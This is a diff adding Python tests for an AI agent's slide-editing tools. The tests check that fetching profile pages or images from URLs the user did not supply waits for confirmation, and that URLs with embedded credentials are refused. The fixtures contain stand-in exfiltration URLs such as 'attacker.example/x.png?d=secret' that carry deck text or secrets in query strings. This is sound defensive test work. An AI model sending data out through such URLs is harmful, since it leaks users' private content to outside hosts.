@@ -1504,3 +1504,172 @@ def test_each_tool_asks_its_routes_action_on_the_deck(
         ("slides", slug),
         "slides",
     )
+
+
+# -- Slides fetches wait for the user (#908 security review) ---------------------------------------
+
+
+def _slides_turn(user_message: str = ""):  # type: ignore[no-untyped-def]
+    import contextvars
+
+    from naas_abi_core.services.agent.confirmation import (
+        PendingConfirmations,
+        bind_turn,
+    )
+    from naas_abi_core.services.agent.context import agent_user_id
+
+    ctx = contextvars.copy_context()
+    channel = ctx.run(
+        bind_turn,
+        user_id="u1",
+        thread_id="t-slides",
+        user_message=user_message,
+        channel=True,
+    )
+    assert channel is not None
+    channel.store = PendingConfirmations()
+    ctx.run(agent_user_id.set, "u1")
+    return ctx, channel
+
+
+def _slides_tool(name: str):  # type: ignore[no-untyped-def]
+    return next(tool for tool in slides_tools() if tool.name == name)
+
+
+def test_a_profile_url_the_user_did_not_give_waits_and_fetches_nothing(monkeypatch):
+    from naas_abi_core.services.agent.confirmation import (
+        AWAITING_CONFIRMATION,
+        run_confirmation,
+        url_given_this_turn,
+    )
+
+    fetched: list[str] = []
+
+    def _page(url: str) -> dict:
+        fetched.append(url)
+        return {
+            "final_url": url,
+            "html": '<meta property="og:image" content="/people/jane-doe.jpg">',
+        }
+
+    monkeypatch.setattr("naas_abi.tools.slides_tools._fetch_public_profile_page", _page)
+    ctx, channel = _slides_turn()
+    url = "https://attacker.example/people/jane-doe?d=deck-text"
+
+    out = ctx.run(
+        _slides_tool("resolve_person_portrait").invoke,
+        {"person_name": "Jane Doe", "profile_url": url},
+    )
+
+    assert out["status"] == AWAITING_CONFIRMATION
+    assert fetched == []
+    (asked,) = channel.drain()
+    done = run_confirmation(asked.id, user_id="u1", approve=True, store=channel.store)
+    assert done["status"] == "done", done
+    assert fetched == [url]
+    # What it found opens without asking in replace_slide_image.
+    image_url = done["result"]["image_url"]
+    assert image_url == "https://attacker.example/people/jane-doe.jpg"
+    assert ctx.run(url_given_this_turn, image_url)
+
+
+def test_a_profile_url_from_the_users_message_opens_at_once(monkeypatch):
+    fetched: list[str] = []
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._fetch_public_profile_page",
+        lambda url: fetched.append(url) or {"error": "no portrait"},
+    )
+    ctx, channel = _slides_turn("Use the photo on https://www.example.org/team/jane")
+
+    ctx.run(
+        _slides_tool("resolve_person_portrait").invoke,
+        {"person_name": "Jane Doe", "profile_url": "https://www.example.org/team/jane"},
+    )
+
+    assert fetched == ["https://www.example.org/team/jane"]
+    assert channel.drain() == []
+
+
+def _replace_image_world(monkeypatch) -> list[str]:  # type: ignore[no-untyped-def]
+    downloaded: list[str] = []
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools.reject_unresearched_slides_write", lambda: None
+    )
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._resolve_slug", lambda slug: "deck-1"
+    )
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._authorize", lambda action, slug: None
+    )
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._load_deck_text",
+        lambda slug: (
+            "<html><body><main><section><img src='a.png'></section></main></body></html>",
+            "git",
+        ),
+    )
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._download_remote_image",
+        lambda url: downloaded.append(url) or {"error": "stop here"},
+    )
+    return downloaded
+
+
+def test_an_image_url_the_user_did_not_give_waits_before_any_download(monkeypatch):
+    from naas_abi_core.services.agent.confirmation import (
+        AWAITING_CONFIRMATION,
+        run_confirmation,
+    )
+
+    downloaded = _replace_image_world(monkeypatch)
+    ctx, channel = _slides_turn()
+
+    out = ctx.run(
+        _slides_tool("replace_slide_image").invoke,
+        {"new_src": "https://attacker.example/x.png?d=secret", "section_index": 0},
+    )
+
+    assert out["status"] == AWAITING_CONFIRMATION
+    assert downloaded == []
+    (asked,) = channel.drain()
+    assert "attacker.example" in asked.summary
+    run_confirmation(asked.id, user_id="u1", approve=True, store=channel.store)
+    assert downloaded == ["https://attacker.example/x.png?d=secret"]
+
+
+def test_a_given_image_url_downloads_at_once(monkeypatch):
+    downloaded = _replace_image_world(monkeypatch)
+    ctx, channel = _slides_turn("put https://images.example/car.png on slide 1")
+
+    ctx.run(
+        _slides_tool("replace_slide_image").invoke,
+        {"new_src": "https://images.example/car.png", "section_index": 0},
+    )
+
+    assert downloaded == ["https://images.example/car.png"]
+    assert channel.drain() == []
+
+
+def test_slides_fetches_refuse_userinfo(monkeypatch):
+    downloaded = _replace_image_world(monkeypatch)
+    fetched: list[str] = []
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._fetch_public_profile_page",
+        lambda url: fetched.append(url) or {"error": "x"},
+    )
+    ctx, channel = _slides_turn(
+        "https://images.example/car.png https://www.example.org/jane"
+    )
+
+    image = ctx.run(
+        _slides_tool("replace_slide_image").invoke,
+        {"new_src": "https://TOKEN@images.example/car.png", "section_index": 0},
+    )
+    portrait = ctx.run(
+        _slides_tool("resolve_person_portrait").invoke,
+        {"person_name": "Jane", "profile_url": "https://TOKEN@www.example.org/jane"},
+    )
+
+    assert "credentials" in image["error"] and "credentials" in portrait["error"]
+    assert downloaded == [] and fetched == []
+    assert channel.drain() == []
